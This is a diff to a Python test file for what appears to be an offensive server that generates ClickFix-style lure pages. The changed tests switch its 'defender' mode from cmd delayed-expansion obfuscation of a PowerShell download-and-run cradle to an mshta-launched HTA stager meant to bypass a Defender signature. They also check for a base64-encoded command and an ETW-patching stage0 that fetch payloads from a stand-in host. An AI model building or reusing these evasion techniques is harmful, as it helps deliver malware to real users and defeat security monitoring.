@@ -1048,8 +1048,8 @@ class FacilitatorTests(unittest.TestCase):
                     server._evasion_flags = saved_ev
                     server._weapon_flags = saved_wp
 
-    def test_weaponization_defender_hides_powershell(self):
-        """POST /api/weaponization defender=true uses delayed expansion to hide powershell."""
+    def test_weaponization_defender_uses_mshta(self):
+        """POST /api/weaponization defender=true uses mshta to bypass ClickFix.ABA."""
         with tempfile.TemporaryDirectory() as tmp:
             root = Path(tmp)
             index_html = (
@@ -1080,20 +1080,17 @@ class FacilitatorTests(unittest.TestCase):
                     self.assertTrue(data['ok'])
                     self.assertTrue(data['flags']['defender'])
                     self.assertTrue(data['launch']['within_budget'])
-                    # Clipboard uses delayed expansion — no literal 'powershell'
                     html = (root / 'index.html').read_text()
-                    self.assertIn('cmd /v:on /c', html)
-                    self.assertIn('set p=power', html)
-                    self.assertIn('!p!shell', html)
-                    self.assertIn('iex((iwr', html)
+                    self.assertIn('mshta ', html)
+                    self.assertIn('stage1.hta', html)
                     self.assertNotIn('powershell', html)
+                    self.assertNotIn('cmd /v:on', html)
                     self.assertNotIn('curl', html)
                     self.assertNotIn('cscript', html)
-                    self.assertIn('http://test.example.com/ttx/stage1.ps1', html)
-                    # No intermediate files needed
+                    self.assertTrue((root / 'stage1.hta').exists())
                     self.assertFalse((root / 'run.cmd').exists())
                     self.assertFalse((root / 'loader.js').exists())
-                    # Revert — standard powershell cradle restored
+                    # Revert — standard powershell cradle restored, HTA removed
                     body = json.dumps({'flags': {'defender': False}}).encode()
                     req = Request(base + '/api/weaponization', data=body,
                                   headers={'Content-Type': 'application/json'})
@@ -1101,6 +1098,7 @@ class FacilitatorTests(unittest.TestCase):
                         json.load(response)
                     html = (root / 'index.html').read_text()
                     self.assertIn('powershell -w hidden', html)
+                    self.assertFalse((root / 'stage1.hta').exists())
                 finally:
                     httpd.shutdown()
                     httpd.server_close()
@@ -1157,7 +1155,7 @@ class FacilitatorTests(unittest.TestCase):
                     server._weapon_flags = saved_wp
 
     def test_weaponization_defender_with_stage0(self):
-        """Defender mode with ETW evasion points cradle at stage0.ps1."""
+        """Defender mode with ETW evasion: HTA downloads stage0.ps1."""
         with tempfile.TemporaryDirectory() as tmp:
             root = Path(tmp)
             index_html = (
@@ -1180,7 +1178,6 @@ class FacilitatorTests(unittest.TestCase):
                 thread.start()
                 try:
                     base = f'http://127.0.0.1:{httpd.server_port}'
-                    # Enable defender + ETW evasion
                     for route, payload in [
                         ('/api/evasion', {'flags': {'etw': True}}),
                         ('/api/weaponization', {'flags': {'defender': True}}),
@@ -1191,11 +1188,17 @@ class FacilitatorTests(unittest.TestCase):
                         with urlopen(req) as response:
                             data = json.load(response)
                         self.assertTrue(data['ok'])
-                    # Clipboard should point at stage0 (ETW is on)
                     html = (root / 'index.html').read_text()
-                    self.assertIn('stage0.ps1', html)
-                    self.assertNotIn('stage1.ps1', html)
-                    # stage0 carries ETW patch
+                    self.assertIn('mshta ', html)
+                    self.assertIn('stage1.hta', html)
+                    self.assertTrue((root / 'stage1.hta').exists())
+                    hta = (root / 'stage1.hta').read_text()
+                    import re as _re
+                    enc_match = _re.search(r'-enc\s+(\S+)', hta)
+                    self.assertIsNotNone(enc_match)
+                    decoded = base64.b64decode(enc_match.group(1)).decode('utf-16-le')
+                    self.assertIn('stage0.ps1', decoded)
+                    self.assertNotIn('stage1.ps1', decoded)
                     stage0 = (root / 'stage0.ps1').read_text()
                     self.assertIn('PSEtwLogProvider', stage0)
                     self.assertIn('http://test.example.com/ttx/stage1.ps1', stage0)
